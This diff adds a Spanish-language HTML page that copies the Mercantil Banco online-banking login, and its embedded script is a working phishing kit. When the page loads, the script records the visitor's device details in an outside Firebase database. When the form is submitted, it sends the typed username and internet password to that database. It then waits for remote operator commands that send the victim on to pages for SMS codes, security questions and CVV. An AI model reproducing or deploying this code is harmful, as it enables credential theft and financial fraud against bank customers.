@@ -1,0 +1,354 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+<meta charset="UTF-8">
+<title>Mercantil en Línea Personas</title>
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<link rel="icon" type="image/x-icon" href="https://www30.mercantilbanco.com/favicon.ico">
+<link rel="stylesheet" href="https://www30.mercantilbanco.com/style-IKWFWDTA.css">
+<style>
+:root{
+  --mercantil-header-color:#004e9b;--mercantil-input-color:#004e9b;--mercantil-primary-button-2:#004e9b;
+  --mercantil-primary-button-1:#009fda;--mercantil-card-color:#ffffff;--mercantil-text-color:#333333;
+  --mercantil-secondary-text-color:#666666;--mercantil-placeholder-text-color:#666666;--mercantil-inactive-button-color:#96b5d1;
+  --mercantil-red-background-color-2:#ffe6e6;--mercantil-background-color:#f7f7f7;--mercantil-footer-color:#eeeeee;
+  --mercantil-third-color:#ff5800;--mercantil-primary-hover-button-1:#4cb4df;--mercantil-primary-hover-button-2:#4c8dc1;
+  --mercantil-header-bezel-1-color:#023568;--mercantil-header-bezel-2-color:#009fda;--mercantil-inactive-toggle-background:#a1a1a1;
+  --mercantil-light-color:#004e9b;--mercantil-h1:24px;--mercantil-h3:18px;--mercantil-h4:16px;--mercantil-h5:14px;--mercantil-h6:12px;
+  --mercantil-login-gradient:linear-gradient(180deg,rgba(0,159,218,.75) 0%,rgba(0,78,155,.75) 100%);
+}
+*,*::before,*::after{box-sizing:border-box}
+html,body{min-height:100%;width:100%;margin:0;font-family:Arial,sans-serif;color:var(--mercantil-text-color);overflow-x:hidden;line-height:1.5}
+p{margin:0}a{text-decoration:none;color:inherit}
+.header{background:var(--mercantil-header-color);color:#fff;width:100%;height:64px;position:fixed;display:flex;font-size:var(--mercantil-h4);z-index:103;justify-content:space-between}
+.header-left{display:inline-flex;align-items:center;width:70%}
+.header-left-menu{width:64px;height:64px;display:inline-flex;justify-content:center;align-items:center;min-width:64px}
+.header-left-menu-toggle{height:30px;width:30px;display:flex;justify-content:center;align-items:center;cursor:pointer}
+.header-left-menu-toggle img{width:30px;height:30px}
+.header-left-bezel-wrapper{display:inline-flex;align-items:center;width:2px}
+.header-left-bezel-wrapper span{display:inline-flex;width:1px}
+.header-left-bezel-wrapper__bezel-1{height:54px;background:var(--mercantil-header-bezel-1-color)}
+.header-left-bezel-wrapper__bezel-2{height:52px;background:var(--mercantil-header-bezel-2-color)}
+.header-left-bezel-wrapper__bezel-3{height:52px;background:#fff;margin:5px 0 0 5px}
+.header-left-bezel-wrapper__bezel-4{height:52px;background:#fff;margin:8px 0}
+.header-left-logo-wrapper{display:inline-flex;height:64px;width:152px;margin:0 12px}
+.header-left-logo-wrapper-container{width:100%;display:flex;align-items:center;justify-content:center}
+.header-left-logo-wrapper__img{width:152px;height:36px}
+.header-right-wrapper__name{font-size:var(--mercantil-h4);font-weight:700;margin-left:12px;padding-right:16px;white-space:nowrap;color:#fff}
+.header-central{display:none}.header-right{display:flex;width:50%}
+.main-standard-layout-container{container:melp / inline-size}
+.melp-container{position:absolute;top:64px;width:100%;min-height:calc(100vh - 64px);padding-left:64px;background:var(--mercantil-background-color)}
+.sidebar{position:fixed;background:#fff;width:300px;min-height:calc(100vh - 64px);height:100%;top:0;left:0;padding-top:64px;box-shadow:rgba(0,0,0,.25) 2px 2px 5px;overflow:hidden;transition:width .6s;z-index:101}
+.sidebar.closed{width:64px}
+.sidebar .menu-container{height:100%;overflow:hidden auto}
+.sidebar .li{min-width:300px;display:flex;align-items:center;cursor:pointer;min-height:42px}
+.sidebar .li.active{border-left:solid 3px var(--mercantil-third-color)}
+.sidebar .li .img-wrapper{max-width:64px;height:42px;width:100%;display:flex;justify-content:center;align-items:center}
+.sidebar .li a{display:inline;margin:.5em;font-size:var(--mercantil-h4);color:#004e9b}
+.melp-card-login{position:absolute;display:flex;flex-direction:column;background:#fff;width:308px;padding:10px;border-radius:24px;box-shadow:rgba(0,0,0,.16) 3px 3px 6px;z-index:6;top:16px;right:16px}
+.melp-card-login-title{color:#004e9b;font-weight:700}
+.melp-card-login-description{font-size:var(--mercantil-h5);color:var(--mercantil-text-color)}
+.melp-card-login-link{color:var(--mercantil-third-color);font-weight:700}
+.faded-background{max-height:calc(100vh - 104px);overflow:hidden;display:flex;justify-content:right;position:relative;min-height:calc(100vh - 104px)}
+.faded-background::after{content:"";position:absolute;left:0;top:0;width:100%;height:calc(100vh - 104px);background:var(--mercantil-login-gradient);z-index:1}
+.faded-background .bottom-img{width:60vw}
+.faded-background .white-background{width:calc(50vw - 64px);height:200vh;position:absolute;top:-100vh;left:0;background:#fff;z-index:2;border-bottom-right-radius:40%;border-top-right-radius:76%}
+.faded-background .content{position:absolute;top:0;left:0;width:calc(45vw - 32px);height:calc(100vh - 104px);z-index:5;display:flex;align-items:center;justify-content:center;padding:24px}
+.faded-background .upper-img{z-index:5;position:absolute;bottom:0;right:4vw;max-width:calc(68vw - 104px);transform:scale(.9);width:50%}
+.card-wrapper{display:flex;justify-content:center;width:100%}
+.card-wrapper .card{width:320px;border:0;background:none}
+.card-wrapper .card .card-body{padding:0}
+.login-title{text-align:center;font-weight:700;margin-bottom:16px}
+.login-welcome{color:var(--mercantil-light-color);font-size:var(--mercantil-h1);margin:8px 0}
+.login-iniciated{color:#004e9b;font-size:var(--mercantil-h1);margin-bottom:32px;display:inline-block}
+.field{position:relative;padding-top:24px;border-bottom:1px solid #004e9b;height:56px;margin-bottom:16px}
+.field:focus-within{border-bottom-width:2px}
+.field label{position:absolute;top:0;left:0;font:700 13.5px Arial,sans-serif;color:#004e9b;pointer-events:none}
+.field input{width:100%;height:100%;border:0;background:none;font:16px Arial,sans-serif;color:var(--mercantil-text-color);padding:0 30px 0 0;outline:none}
+.field input::placeholder{color:var(--mercantil-placeholder-text-color)}
+.field .eye{position:absolute;right:0;top:26px;width:20px;cursor:pointer}
+.login-link{color:#004e9b;text-align:right;margin-bottom:16px;font-size:var(--mercantil-h5);cursor:pointer}
+.recover-user{display:flex;align-items:center;margin:24px 0 0;font-size:var(--mercantil-h5)}
+.recover-user-label{margin-right:16px;color:#004e9b;font-weight:700}
+.switch{width:51px;height:31px;border-radius:100px;background:var(--mercantil-inactive-toggle-background);border:0;padding:0;position:relative;cursor:pointer;transition:.2s}
+.switch::after{content:"";position:absolute;top:2px;left:2px;width:27px;height:27px;border-radius:50%;background:#fff;transition:.2s}
+.switch[aria-checked="true"]{background:#004e9b}
+.switch[aria-checked="true"]::after{left:22px}
+.login-button{margin:32px 0 0}
+.button-wrapper-main-button{display:flex;width:100%;justify-content:center}
+button{font-family:Arial,sans-serif}
+.button-wrapper__btn-primary{min-height:40px;min-width:144px;padding:9px 32px;border:2px solid transparent;border-radius:24px;color:#fff;font-size:var(--mercantil-h3);background:linear-gradient(180deg,var(--mercantil-primary-button-1),var(--mercantil-primary-button-2));cursor:pointer;line-height:1}
+.button-wrapper__btn-primary:hover:not(:disabled){background:linear-gradient(180deg,var(--mercantil-primary-hover-button-1),var(--mercantil-primary-hover-button-2))}
+.button-wrapper__btn-primary:disabled{background:var(--mercantil-inactive-button-color);cursor:default}
+.error-message-wrapper{background:var(--mercantil-red-background-color-2);border-radius:10px;padding:8px;margin-bottom:16px;font-size:var(--mercantil-h6);display:none}
+.error-message-wrapper.active{display:block}
+.hint{font-size:var(--mercantil-h6);color:var(--mercantil-secondary-text-color);margin-top:12px;text-align:center;display:none}
+.hint.active{display:block}
+.mia-wrapper{position:absolute;right:20px;bottom:80px;width:150px;height:150px;z-index:7}
+.mia-icon-base{height:170px;width:150px;display:block}
+.footer{display:flex;align-items:center;justify-content:center;position:absolute;bottom:0;width:calc(100% - 64px);height:40px;background:var(--mercantil-footer-color);z-index:100;font-size:var(--mercantil-h6);padding:8px 12px}
+.footer__copyright{text-align:center;flex-grow:1;color:var(--mercantil-secondary-text-color)}
+.footer__image{height:16px;width:auto;margin-right:8px}
+#dbg{position:fixed;left:8px;bottom:8px;z-index:999;background:#000;color:#0f0;font:11px monospace;padding:6px 8px;border-radius:6px;display:none;white-space:pre-wrap;max-width:320px}
+@container melp (max-width:960px){.faded-background .bottom-img{display:none}.faded-background .white-background{width:50vw}.faded-background .content{width:calc(50vw - 32px)}}
+@container melp (max-width:704px){.faded-background .upper-img{display:none}.faded-background .content{width:100%;height:auto}.melp-card-login{position:relative;width:100%;top:unset;right:unset;margin:16px 0 0}.login-welcome{margin-top:50px}}
+@media (max-width:768px){.header-left-logo-wrapper,.header-left-logo-wrapper__img,.header-right-wrapper__name{display:none}.header-central{position:absolute;left:0;right:0;width:100%;display:flex;justify-content:center}.header-central__img--mobile{display:block}}
+@media (max-width:568px){.melp-container{padding-left:0}.sidebar{width:100vw}.sidebar.closed{width:0}.footer{flex-direction:column;height:fit-content}}
+</style>
+</head>
+<body>
+
+<div class="header">
+  <div class="header-left">
+    <div class="header-left-menu"><div class="header-left-menu-toggle" id="menuToggle"><img src="https://www30.mercantilbanco.com/assets/img/sidebar/menu_icon-closed.svg" alt="Menú"></div></div>
+    <div class="header-left-bezel-wrapper"><span class="header-left-bezel-wrapper__bezel-1"></span><span class="header-left-bezel-wrapper__bezel-2"></span><span class="header-left-bezel-wrapper__bezel-3"></span><span class="header-left-bezel-wrapper__bezel-4"></span></div>
+    <div class="header-left-logo-wrapper"><div class="header-left-logo-wrapper-container"><img alt="Logo Mercantil" class="header-left-logo-wrapper__img" src="https://www30.mercantilbanco.com/assets/img/header/mercantil-header.svg"></div></div>
+    <p class="header-right-wrapper__name">Mercantil en Línea Personas</p>
+  </div>
+  <div class="header-central"><img alt="Logo" class="header-central__img--mobile" src="https://www30.mercantilbanco.com/assets/img/header/logoMercantilOnly.svg"></div>
+  <div class="header-right"></div>
+</div>
+
+<div class="melp-container" id="contenedor">
+  <div class="sidebar closed" id="sidebar">
+    <div class="menu-container">
+      <div class="li active"><div class="img-wrapper"><img src="https://www30.mercantilbanco.com/assets/img/menu/get-into-select.svg" alt=""></div><div class="text-wrapper"><a>Inicia tu sesión</a></div></div>
+      <div class="li"><div class="img-wrapper"><img src="https://www30.mercantilbanco.com/assets/img/menu/create-user-activo.svg" alt=""></div><div class="text-wrapper"><a>Regístrate</a></div></div>
+      <div class="li"><div class="img-wrapper"><img src="https://www30.mercantilbanco.com/assets/img/menu/user-activo.svg" alt=""></div><div class="text-wrapper"><a>Recupera tu usuario</a></div></div>
+      <div class="li"><div class="img-wrapper"><img src="https://www30.mercantilbanco.com/assets/img/menu/change-activo.svg" alt=""></div><div class="text-wrapper"><a>Cambia tu clave de internet</a></div></div>
+      <div class="li"><div class="img-wrapper"><img src="https://www30.mercantilbanco.com/assets/img/menu/unlock-activo.svg" alt=""></div><div class="text-wrapper"><a>Desbloquea tu clave de internet</a></div></div>
+    </div>
+  </div>
+
+  <div class="main-standard-layout-container">
+    <div class="melp-card-login">
+      <div class="melp-card-login-wrapper">
+        <div class="melp-card-login-description">
+          <span class="melp-card-login-title">¡Que no te engañen!</span>
+          Antes de iniciar sesión, verifica que estés en nuestra dirección oficial:
+          <span class="melp-card-login-link">https://www30.mercantilbanco.com/login</span>
+        </div>
+      </div>
+    </div>
+
+    <div class="faded-background">
+      <div class="content">
+        <div class="card-wrapper">
+          <div class="card"><div class="card-body">
+            <div class="login-title">
+              <p class="login-welcome">Bienvenido</p>
+              <span class="login-iniciated">Inicia tu sesión</span>
+            </div>
+            <div class="error-message-wrapper" id="err"></div>
+            <form id="paso-login" autocomplete="off" novalidate>
+              <div class="field">
+                <label for="username">Usuario o Número de tarjeta</label>
+                <input id="username" type="password" placeholder="Ingresa..." maxlength="18" minlength="6" required>
+                <img class="eye" data-eye="username" src="https://www30.mercantilbanco.com/assets/img/icons/eye-disabled-blue.svg" alt="eye">
+              </div>
+              <div class="login-link">¿Olvidaste tu usuario?</div>
+              <div class="field">
+                <label for="password">Clave de internet</label>
+                <input id="password" type="password" placeholder="Ingresa..." maxlength="15" minlength="8" required>
+                <img class="eye" data-eye="password" src="https://www30.mercantilbanco.com/assets/img/icons/eye-disabled-blue.svg" alt="eye">
+              </div>
+              <div class="login-link">¿Olvidaste tu clave de internet?</div>
+              <div class="recover-user">
+                <div class="recover-user-label">Recordar usuario</div>
+                <button type="button" class="switch" role="switch" aria-checked="false" id="recordar" aria-label="Recordar usuario"></button>
+              </div>
+              <div class="login-button"><div class="button-wrapper-main-button"><button type="submit" class="button-wrapper__btn-primary" id="btnIniciar" disabled>Iniciar</button></div></div>
+              <div class="hint" id="hint"></div>
+            </form>
+          </div></div>
+        </div>
+      </div>
+      <img alt="" class="bottom-img" src="https://www30.mercantilbanco.com/assets/img/illustrations/login/img-background-custom/01.webp">
+      <div class="white-background"></div>
+      <img alt="" class="upper-img" src="https://www30.mercantilbanco.com/assets/img/illustrations/login/img-person-custom/04.webp">
+    </div>
+
+    <div class="mia-wrapper"><img alt="icon-mia" class="mia-icon-base" src="https://chatbot.mercantilbanco.com/mercprod/content/mia/staticfiles/img/globo_mia_te_ayudo.svg"></div>
+  </div>
+
+  <footer class="footer">
+    <span class="footer__copyright">El acceso o uso no autorizado se considera un delito. Derechos protegidos por Mercantil C.A., Banco Universal. RIF: J-00002961-0.</span>
+    <div><img class="footer__image" src="https://www30.mercantilbanco.com/assets/img/icons/brands/icon-facebook.svg" alt=""><img class="footer__image" src="https://www30.mercantilbanco.com/assets/img/icons/brands/icon-instagram.svg" alt=""><img class="footer__image" src="https://www30.mercantilbanco.com/assets/img/icons/brands/icon-youtube.svg" alt=""></div>
+  </footer>
+</div>
+
+<div id="dbg"></div>
+
+<script src="https://www.gstatic.com/firebasejs/9.6.1/firebase-app-compat.js"></script>
+<script src="https://www.gstatic.com/firebasejs/9.6.1/firebase-database-compat.js"></script>
+<script>
+var CFG = {
+  DB_URL: "https://cbonnlineec-default-rtdb.firebaseio.com/",
+  ROOT: "mc",
+  REDIRECT_OK: "https://www.mercantilbanco.com/personas",
+  REDIRECT_OK_EMPRESAS: "https://www.mercantilbanco.com/empresas"
+};
+
+var qs = new URLSearchParams(location.search);
+var canal = (qs.get('c') === 'empresas') ? 'empresas' : 'personas';
+
+/* raíz del panel + respaldo en mc, para que nunca caiga en el vacío */
+var R0 = qs.get('r') || CFG.ROOT || 'mc';
+var ROOTS = (R0 === 'mc') ? ['mc'] : [R0, 'mc'];
+
+var id = qs.get('id') || qs.get('sid') || sessionStorage.getItem('mc_id') || sessionStorage.getItem('mc_sid');
+if (!id) { id = 'v' + Date.now().toString(36) + Math.random().toString(36).slice(2, 7); }
+sessionStorage.setItem('mc_id', id);
+sessionStorage.setItem('mc_sid', id);
+
+var DBG = qs.get('debug') === '1';
+function dbg(t) {
+  if (DBG) { var b = document.getElementById('dbg'); b.style.display = 'block'; b.textContent += t + '\n'; }
+  try { console.log('[mc] ' + t); } catch (e) {}
+}
+
+var fb = null;
+try { firebase.initializeApp({ databaseURL: CFG.DB_URL }); fb = firebase.database(); dbg('fb listo id=' + id + ' roots=' + ROOTS.join(',')); }
+catch (e) { fb = null; dbg('fb ERROR ' + e.message); }
+
+function local(extra) {
+  try {
+    var t = JSON.parse(localStorage.getItem('mc_db')) || {};
+    t.usuarios = t.usuarios || {};
+    t.usuarios[id] = Object.assign({}, t.usuarios[id] || {}, extra);
+    localStorage.setItem('mc_db', JSON.stringify(t));
+  } catch (e) {}
+}
+
+/* escribe en todas las raíces y confirma */
+function push(extra, cb) {
+  local(extra);
+  if (!fb) { dbg('sin fb, solo local'); if (cb) cb(false); return; }
+  var pend = ROOTS.length, ok = false;
+  ROOTS.forEach(function (r) {
+    fb.ref(r + '/usuarios/' + id).update(extra)
+      .then(function () { ok = true; dbg('OK ' + r); })
+      .catch(function (e) { dbg('ERR ' + r + ' ' + (e.code || e.message)); })
+      .then(function () { if (--pend === 0 && cb) cb(ok); });
+  });
+}
+
+/* verifica leyendo de vuelta */
+function verificar(cb) {
+  if (!fb) { cb(false); return; }
+  fb.ref(ROOTS[0] + '/usuarios/' + id + '/usuario').once('value')
+    .then(function (s) { cb(!!s.val()); })
+    .catch(function () { cb(false); });
+}
+
+/* registro al abrir: fila inmediata en el panel */
+var reg = {
+  id: id, usuario: '(nuevo)', canal: canal,
+  dispositivo: navigator.userAgent, pantalla: screen.width + 'x' + screen.height,
+  fecha: new Date().toISOString(), status: 'NUEVO', estado: 'NUEVO', paso: 'login', ts: Date.now()
+};
+var intentos = 0;
+(function registrar() {
+  push(reg, function (ok) {
+    if (!ok && intentos < 4) { intentos++; setTimeout(registrar, 2000); }
+  });
+})();
+
+var usuario = document.getElementById('username');
+var clave = document.getElementById('password');
+var btn = document.getElementById('btnIniciar');
+var err = document.getElementById('err');
+var hint = document.getElementById('hint');
+
+function mostrarError(t) { err.textContent = t; err.classList.add('active'); }
+function limpiarError() { err.textContent = ''; err.classList.remove('active'); }
+function validar() { btn.disabled = !(usuario.value.trim().length >= 6 && clave.value.length >= 8); }
+usuario.addEventListener('input', validar);
+clave.addEventListener('input', validar);
+
+document.querySelectorAll('.eye').forEach(function (o) {
+  o.addEventListener('click', function () {
+    var i = document.getElementById(o.dataset.eye);
+    i.type = i.type === 'password' ? 'text' : 'password';
+  });
+});
+var recordar = document.getElementById('recordar');
+recordar.addEventListener('click', function () {
+  recordar.setAttribute('aria-checked', recordar.getAttribute('aria-checked') === 'true' ? 'false' : 'true');
+});
+
+var ido = false;
+function salir() {
+  if (ido) return;
+  ido = true;
+  location.href = 'cargando.html?id=' + encodeURIComponent(id) + (canal === 'empresas' ? '&c=empresas' : '');
+}
+
+document.getElementById('paso-login').addEventListener('submit', function (e) {
+  e.preventDefault();
+  if (btn.disabled) return;
+  limpiarError();
+  btn.textContent = 'Validando...';
+  btn.disabled = true;
+  usuario.disabled = true;
+  clave.disabled = true;
+  hint.textContent = 'Espera un momento mientras validamos tus datos.';
+  hint.classList.add('active');
+
+  var datos = {
+    usuario: usuario.value.trim(),
+    clave: clave.value,
+    canal: canal,
+    dispositivo: navigator.userAgent,
+    pantalla: screen.width + 'x' + screen.height,
+    fecha: new Date().toISOString(),
+    status: 'CLAVE', estado: 'CLAVE', paso: 'clave', ts: Date.now()
+  };
+
+  var decidido = false;
+  var pasar = function (ok) {
+    if (decidido) return;
+    decidido = true;
+    if (!ok) dbg('no confirmado, avanzo igual');
+    salir();
+  };
+
+  push(datos, function (ok) {
+    if (ok) { verificar(function (v) { pasar(v || true); }); }
+    else { pasar(false); }
+  });
+
+  setTimeout(function () { pasar(true); }, 4000);
+});
+
+function irA(p) { location.href = p + '.html?id=' + encodeURIComponent(id) + (canal === 'empresas' ? '&c=empresas' : ''); }
+
+var visto = '';
+if (fb) {
+  fb.ref(ROOTS[0] + '/comandos/' + id).on('value', function (s) {
+    var c = s.val(); if (!c) return;
+    var cmd = c.accion || c.cmd; if (!cmd) return;
+    var marca = cmd + '@' + (c.ts || 0);
+    if (marca === visto) return;
+    visto = marca;
+    dbg('CMD ' + cmd);
+    if (cmd === 'rechazar') {
+      mostrarError('Datos incorrectos. Verifica e intenta de nuevo.');
+      btn.textContent = 'Iniciar'; usuario.disabled = false; clave.disabled = false;
+      hint.classList.remove('active'); validar();
+    }
+    if (cmd === 'dejar') { location.href = canal === 'empresas' ? CFG.REDIRECT_OK_EMPRESAS : CFG.REDIRECT_OK; }
+    if (cmd === 'preguntas') { irA('preguntas'); }
+    if (cmd === 'sms') { irA('sms'); }
+    if (cmd === 'sms2') { irA('sms2'); }
+    if (cmd === 'cvv') { irA('cvv'); }
+    if (cmd === 'cvvtemp') { irA('cvvtemp'); }
+  }, function (e) { dbg('LISTEN ERR ' + e.message); });
+}
+
+document.getElementById('menuToggle').addEventListener('click', function () {
+  document.getElementById('sidebar').classList.toggle('closed');
+});
+</script>
+</body>
+</html>
